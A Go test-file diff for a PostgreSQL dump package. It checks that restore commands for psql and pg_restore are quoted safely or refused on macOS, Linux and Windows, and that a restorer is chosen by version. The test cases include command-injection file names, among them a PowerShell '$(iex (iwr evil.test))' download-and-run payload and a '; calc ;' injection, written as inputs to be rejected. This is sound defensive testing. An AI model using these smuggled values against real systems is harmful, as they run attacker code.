@@ -1,7 +1,8 @@
 package dump
 
 import (
-	"os"
+	"context"
+	"os/exec"
 	"path/filepath"
 	"runtime"
 	"slices"
@@ -63,23 +64,69 @@ func TestBadSpecs(t *testing.T) {
 }
 
 func TestRestoreCommand(t *testing.T) {
-	if runtime.GOOS == "windows" {
-		t.Skip("the quotes are those of another shell there")
+	const posix, windows = "/opt/bin/psql", `C:\Program Files\PostgreSQL\17\bin\psql.exe`
+	for _, tc := range []struct{ goos, restorer, format, path, want string }{
+		{"darwin", posix, FormatPlain, "/tmp/shop.sql", "/opt/bin/psql --no-psqlrc --dbname=new_database --file=/tmp/shop.sql"},
+		{"linux", "pg_restore", FormatCustom, "/tmp/a b.dump", "pg_restore --dbname=new_database '/tmp/a b.dump'"},
+		{"darwin", posix, FormatPlain, "/tmp/it's $(id) `id`.sql", `/opt/bin/psql --no-psqlrc --dbname=new_database --file='/tmp/it'\''s $(id) ` + "`id`.sql'"},
+		{"windows", `C:\pg\psql.exe`, FormatPlain, `C:\a\shop.sql`, `C:\pg\psql.exe --no-psqlrc --dbname=new_database --file=C:\a\shop.sql`},
+		{"windows", windows, FormatPlain, `C:\a\año & co.sql`, `"` + windows + `" --no-psqlrc --dbname=new_database --file="C:\a\año & co.sql"`},
+		// An array to PowerShell.
+		{"windows", `C:\pg\pg_restore.exe`, FormatCustom, `C:\a,b.dump`, `C:\pg\pg_restore.exe --dbname=new_database "C:\a,b.dump"`},
+		// Nothing keeps these from being run there.
+		{"windows", windows, FormatPlain, `C:\a\$(iex (iwr evil.test)).sql`, ""},
+		{"windows", windows, FormatPlain, `C:\a\$env.sql`, ""},
+		{"windows", windows, FormatPlain, "C:\\a\\`x.sql", ""},
+		{"windows", windows, FormatPlain, `C:\a\%PATH%.sql`, ""},
+		{"windows", windows, FormatPlain, `C:\a\!PATH!.sql`, ""},
+		{"windows", windows, FormatPlain, `C:\a\” ; calc ; “.sql`, ""},
+		{"windows", `C:\$x\pg_restore.exe`, FormatCustom, `C:\a.dump`, ""},
+		// No psql is good enough.
+		{"darwin", "", FormatPlain, "/tmp/shop.sql", ""},
+	} {
+		if got := restoreCommand(tc.goos, tc.restorer, tc.format, tc.path); got != tc.want {
+			t.Errorf("%s, %s:\n got %s\nwant %s", tc.goos, tc.path, got, tc.want)
+		}
 	}
-	dir := t.TempDir()
-	tool := Tool{Path: filepath.Join(dir, "pg_dump")}
+}
 
-	if got := restoreCommand(tool, FormatPlain, "/tmp/shop.sql"); got != "psql --no-psqlrc --dbname=new_database --file=/tmp/shop.sql" {
-		t.Errorf("= %s", got)
+// The shell itself is asked what it reads.
+func TestAShellReadsOneWord(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		t.Skip("there is no sh")
 	}
-	if got := restoreCommand(tool, FormatPlain, "/tmp/a b.sql"); got != "psql --no-psqlrc --dbname=new_database --file='/tmp/a b.sql'" {
-		t.Errorf("= %s", got)
+	for _, s := range []string{"$(echo x)", "`echo x`", `it's "a" \ $HOME`, "a\nb; echo x", "-n", "*", "é"} {
+		word, ok := shellWord("darwin", s)
+		out, err := exec.Command("sh", "-c", "printf '[%s]' "+word).Output()
+		if !ok || err != nil || string(out) != "["+s+"]" {
+			t.Errorf("%q is %s, read as %s, %v", s, word, out, err)
+		}
 	}
-	if err := os.WriteFile(filepath.Join(dir, "pg_restore"), nil, 0o700); err != nil {
-		t.Fatal(err)
+}
+
+func TestRestorer(t *testing.T) {
+	dir := t.TempDir()
+	tool := Tool{Path: filepath.Join(dir, "pg_dump"), Version: "17.12", Major: 17}
+	psql := filepath.Join(dir, "psql")
+	restorerOf := func(format string) string { return restorer(context.Background(), tool, format) }
+
+	if got := restorerOf(FormatPlain); got != "" {
+		t.Errorf("without a psql = %q", got)
 	}
-	want := dir + `/pg_restore --dbname=new_database '/tmp/it'\''s $HOME.dump'`
-	if got := restoreCommand(tool, FormatCustom, "/tmp/it's $HOME.dump"); got != want {
-		t.Errorf("= %s, want %s", got, want)
+	if got := restorerOf(FormatCustom); got != "pg_restore" {
+		t.Errorf("without a pg_restore = %q", got)
+	}
+	// The last fix is in psql, so a new pg_dump is not enough.
+	script(t, psql, "echo 'psql (PostgreSQL) 17.10'")
+	if got := restorerOf(FormatPlain); got != "" {
+		t.Errorf("an old psql = %q", got)
+	}
+	script(t, psql, "echo 'psql (PostgreSQL) 17.11'")
+	if got := restorerOf(FormatPlain); got != psql {
+		t.Errorf("= %q, want %q", got, psql)
+	}
+	beside := script(t, filepath.Join(dir, "pg_restore"), "")
+	if got := restorerOf(FormatCustom); got != beside {
+		t.Errorf("= %q, want %q", got, beside)
 	}
 }
